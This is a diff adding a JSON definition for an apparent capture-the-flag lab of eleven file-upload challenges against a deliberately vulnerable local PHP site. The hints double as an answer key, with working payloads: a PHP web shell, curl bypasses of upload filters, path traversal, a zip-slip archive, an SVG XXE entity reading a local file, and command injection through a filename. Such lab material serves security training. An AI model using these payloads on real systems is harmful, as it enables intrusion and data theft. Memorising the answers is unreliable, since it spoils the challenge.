@@ -1,0 +1,202 @@
+{
+  "id": "file-upload",
+  "order": 150,
+  "title": "File upload",
+  "flag_prefix": "upload",
+  "app": "Stopbath",
+  "app_kind": "a film lab's drop-off site",
+  "summary": "Eleven trays that each take a file and check it their own way: in the browser only, by the Content-Type, by a list of banned extensions, by an extension that is only looked for, by the first bytes, by a filter that runs once. Then a path in the name, a race with the scanner, a zip that unpacks outside its folder, an SVG read as XML, and a file name that ends up in a command.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "one PHP program per tray"
+  ],
+  "compose": "file-upload",
+  "services": [
+    {
+      "name": "Stopbath",
+      "url": "http://127.0.0.1:8280"
+    }
+  ],
+  "brief": [
+    "Stopbath is a film lab. You drop off prints, negatives, scans and frames at eleven trays, and each tray has its own idea of what a picture is. What a tray accepts is kept on the server and can be asked for again at /<tray>/files/<name>.",
+    "The web server runs a kept file as PHP if its name ends in .php, .phtml or .phar, and sends every other file as it is. Get each tray to keep a file that runs, or to do something worse with one that does not, and read the tray's key."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8280. /about says how the lab is built.",
+    "Flags look like FLAG{upload_xxxxxxxx} and are dealt again for every new container.",
+    "Ten trays keep their key in a file whose name you cannot guess, key-….txt, in the tray's own folder: you have to run a command to find it. A file that runs is run in that folder, so `ls` and `cat key-*.txt` are enough. Frames keeps its key in /srv/stopbath/frames/secret.txt.",
+    "Three folders never run anything, whatever a file in them is called: files/inbox/ (Album inbox), files/sheets/ (Contact sheets) and files/prints/ (Labels).",
+    "256 KB per file. Each tray keeps its forty newest files.",
+    "You are meant to run code. Each tray has its own account: a shell in one tray does not read the key of another.",
+    "`docker compose restart file-upload` empties every tray. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "counter",
+      "tier": "easy",
+      "points": 100,
+      "title": "Front counter",
+      "where": "/counter",
+      "objective": "The form only lets you choose pictures. Get the tray to keep a PHP file, run it, and read the key-….txt file of /srv/stopbath/counter.",
+      "hints": [
+        "Pick a file that is not a picture and watch: it is refused without anything being sent. Who did the refusing?",
+        "The check is a script in the page. A request that does not come from the page never meets it: curl, or a proxy that changes the request on its way out.",
+        "printf '<?php system($_GET[0]); ?>' > shell.php ; curl -F 'file=@shell.php' http://127.0.0.1:8280/counter ; then open /counter/files/shell.php?0=ls"
+      ],
+      "technique": "Validation in the browser only",
+      "ref": "#client-side"
+    },
+    {
+      "id": "proofs",
+      "tier": "easy",
+      "points": 100,
+      "title": "Proof sheets",
+      "where": "/proofs",
+      "objective": "Pictures only, and this time the server checks. Get it to keep a PHP file anyway and read the tray's key.",
+      "hints": [
+        "Send a .php and read the refusal: it quotes the kind of file the upload said it was.",
+        "Every file in an upload travels with a Content-Type line. It is written by whoever sends the request.",
+        "curl -F 'file=@shell.php;type=image/png' http://127.0.0.1:8280/proofs ; then /proofs/files/shell.php?0=ls"
+      ],
+      "technique": "A trusted Content-Type",
+      "ref": "#content-type"
+    },
+    {
+      "id": "prints",
+      "tier": "medium",
+      "points": 200,
+      "title": "Print orders",
+      "where": "/prints",
+      "objective": "Any file is accepted except the kinds on the lab's list, and .php is on it, in capitals too. Get a file that runs and read the tray's key.",
+      "hints": [
+        ".php is refused, and so are a dozen relatives. /about says which names the web server runs. Compare the two lists.",
+        "The server runs .php, .phtml and .phar. The list of banned extensions has one of the three.",
+        "curl -F 'file=@shell.php;filename=shell.phtml' http://127.0.0.1:8280/prints ; then /prints/files/shell.phtml?0=ls"
+      ],
+      "technique": "A list of banned extensions with a gap",
+      "ref": "#extension"
+    },
+    {
+      "id": "negatives",
+      "tier": "medium",
+      "points": 200,
+      "title": "Negatives",
+      "where": "/negatives",
+      "objective": "The name of the file has to say it is a picture: .jpg, .png or .gif. Get a file that runs and read the tray's key.",
+      "hints": [
+        "The name has to say that the file is a picture. Does it have to say it at the end?",
+        "The check looks for .jpg, .png or .gif anywhere in the name. The web server only cares about how the name ends.",
+        "curl -F 'file=@shell.php;filename=shell.jpg.php' http://127.0.0.1:8280/negatives ; then /negatives/files/shell.jpg.php?0=ls"
+      ],
+      "technique": "Double extension against a pattern that is not anchored",
+      "ref": "#extension"
+    },
+    {
+      "id": "scans",
+      "tier": "medium",
+      "points": 200,
+      "title": "Flatbed scans",
+      "where": "/scans",
+      "objective": "Names are not trusted here: the file is opened, and it has to start like a JPEG, a PNG or a GIF. Get a file that runs and read the tray's key.",
+      "hints": [
+        "Only the first bytes are looked at. What comes after them, and what the file is called, is up to you.",
+        "A GIF starts with the six letters GIF89a. PHP prints what is outside its tags as it is and runs what is inside, so six letters in front do no harm.",
+        "printf 'GIF89a<?php system($_GET[0]); ?>' > scan.php ; curl -F 'file=@scan.php' http://127.0.0.1:8280/scans ; then /scans/files/scan.php?0=ls"
+      ],
+      "technique": "Magic bytes in front of the code",
+      "ref": "#magic-bytes"
+    },
+    {
+      "id": "retouch",
+      "tier": "medium",
+      "points": 200,
+      "title": "Retouching",
+      "where": "/retouch",
+      "objective": "Whatever makes a name look like a program (.php, .phtml, .phar) is taken off it before the file is kept. Get a file that runs and read the tray's key.",
+      "hints": [
+        "Upload shell.php and look at the name it was kept under.",
+        "The extension is taken out once, in one pass. Write a name that becomes shell.php when a .php is taken out of the middle of it.",
+        "curl -F 'file=@shell.php;filename=shell.p.phphp' http://127.0.0.1:8280/retouch ; it is kept as shell.php"
+      ],
+      "technique": "A filter that removes the extension once",
+      "ref": "#extension"
+    },
+    {
+      "id": "albums",
+      "tier": "hard",
+      "points": 300,
+      "title": "Album inbox",
+      "where": "/albums",
+      "objective": "Anything is accepted, because it is kept in files/inbox/ and nothing is ever run from there. Run a file anyway and read the tray's key.",
+      "hints": [
+        "Upload a .php: it is kept, and when you ask for it you get its text back. The inbox is doing its job. The form has a second field.",
+        "\"Save as\" is put after files/inbox/ exactly as you write it. A name can be a path.",
+        "curl -F 'file=@shell.php' -F 'save_as=../shell.php' http://127.0.0.1:8280/albums ; then /albums/files/shell.php?0=ls"
+      ],
+      "technique": "Path traversal in the name the file is saved under",
+      "ref": "#name-is-a-path"
+    },
+    {
+      "id": "drying",
+      "tier": "hard",
+      "points": 300,
+      "title": "Drying line",
+      "where": "/drying",
+      "objective": "A scanner checks every file, by its name and by its first bytes, and takes down what is not a picture. Nothing wrong gets to stay. Read the tray's key.",
+      "hints": [
+        "Upload a .php and time the answer: it takes a second and a half to be refused. Where is the file during that second and a half?",
+        "It is hung up first, under its own name, and taken down once the scanner has looked. Ask for it while the scanner is looking.",
+        "Start the upload in the background (curl ... &) and ask for /drying/files/shell.php?0=cat%20key-*.txt in a loop until it answers."
+      ],
+      "technique": "Race condition: kept, then checked, then deleted",
+      "ref": "#race"
+    },
+    {
+      "id": "contact",
+      "tier": "hard",
+      "points": 300,
+      "title": "Contact sheets",
+      "where": "/contact",
+      "objective": "A zip of pictures is unpacked into a folder of its own under files/sheets/, and nothing is ever run from the sheets. Run a file anyway and read the tray's key.",
+      "hints": [
+        "Upload a zip with a .php in it: the page lists every file it unpacked, under the name it has inside the archive.",
+        "Each file is written to the sheet's folder plus that name. The name is yours to choose, and it can start with ../",
+        "python3 -c \"import zipfile; z=zipfile.ZipFile('sheet.zip','w'); z.writestr('../../shell.php', open('shell.php').read()); z.close()\" ; upload sheet.zip ; then /contact/files/shell.php?0=ls"
+      ],
+      "technique": "Zip slip: an archive entry that leaves its folder",
+      "ref": "#archives"
+    },
+    {
+      "id": "frames",
+      "tier": "hard",
+      "points": 300,
+      "title": "Frames",
+      "where": "/frames",
+      "objective": "Only .svg drawings are accepted, they are kept under a name the lab chooses, and an .svg is never run. Read /srv/stopbath/frames/secret.txt.",
+      "hints": [
+        "No file of yours will run here. But the lab reads the drawing, and it shows you something it found in it.",
+        "An SVG is XML, and the label on the shelf prints the drawing's <title>. XML lets a document define an entity whose value is the content of a file.",
+        "<!DOCTYPE svg [<!ENTITY key SYSTEM \"file:///srv/stopbath/frames/secret.txt\">]> before the <svg>, and <title>&key;</title> inside it"
+      ],
+      "technique": "XXE in an uploaded SVG",
+      "ref": "#not-run"
+    },
+    {
+      "id": "labels",
+      "tier": "final",
+      "points": 500,
+      "title": "Labels",
+      "where": "/labels",
+      "objective": "The careful desk. The name has to end in .jpg, .jpeg, .png or .gif, the file has to start like a picture, and it is kept in files/prints/, where nothing is ever run. Read the tray's key.",
+      "hints": [
+        "Stop looking at the content: it is checked properly and it will never run. What else of yours does this tray use, and what for?",
+        "The label carries the output of a checksum program that is run on the print, by its name. Upload a picture called a b.jpg and read the label.",
+        "Upload any GIF under the name x;cat key-*.txt;#.jpg  (curl -F 'file=@print.gif;filename=\"x;cat key-*.txt;#.jpg\"' http://127.0.0.1:8280/labels). A file name cannot contain a slash, and this one does not need any."
+      ],
+      "technique": "The file name is the payload: command injection through it",
+      "ref": "#name-is-payload"
+    }
+  ]
+}
